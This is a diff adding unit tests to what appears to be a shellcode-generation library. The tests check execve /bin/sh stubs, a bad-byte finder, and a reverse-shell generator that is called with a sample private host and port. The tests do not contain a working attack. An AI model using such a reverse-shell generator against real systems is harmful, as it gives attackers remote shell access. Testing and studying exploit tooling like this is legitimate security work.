@@ -38,3 +38,31 @@ def test_nop_sled_custom_nop_non_divisible_length():
 def test_execve_stub_is_nonempty_and_ends_in_syscall():
     assert shellcode.EXECVE_BIN_SH_X86_64.endswith(b"\x0f\x05")
     assert b"/bin//sh" in shellcode.EXECVE_BIN_SH_X86_64
+
+
+def test_execve_x86_stub_ends_in_int80():
+    assert shellcode.EXECVE_BIN_SH_X86.endswith(b"\xcd\x80")
+    assert b"/bin" in shellcode.EXECVE_BIN_SH_X86
+    assert b"//sh" in shellcode.EXECVE_BIN_SH_X86
+
+
+def test_find_bad_bytes():
+    data = bytes([0x00, 0x41, 0x0a, 0x42, 0x0d])
+    assert shellcode.find_bad_bytes(data, b"\x00\x0a\x0d") == [0, 10, 13]
+
+
+def test_reverse_shell_contains_ip_and_port_and_execve_tail():
+    code = shellcode.reverse_shell_x86_64("192.168.1.50", 9001)
+    assert code.endswith(shellcode.EXECVE_BIN_SH_X86_64)
+    assert bytes([192, 168, 1, 50]) in code
+    assert (9001).to_bytes(2, "big") in code
+
+
+def test_reverse_shell_rejects_bad_ip():
+    with pytest.raises(ValueError):
+        shellcode.reverse_shell_x86_64("not.an.ip", 1234)
+
+
+def test_reverse_shell_rejects_bad_port():
+    with pytest.raises(ValueError):
+        shellcode.reverse_shell_x86_64("127.0.0.1", 100000)
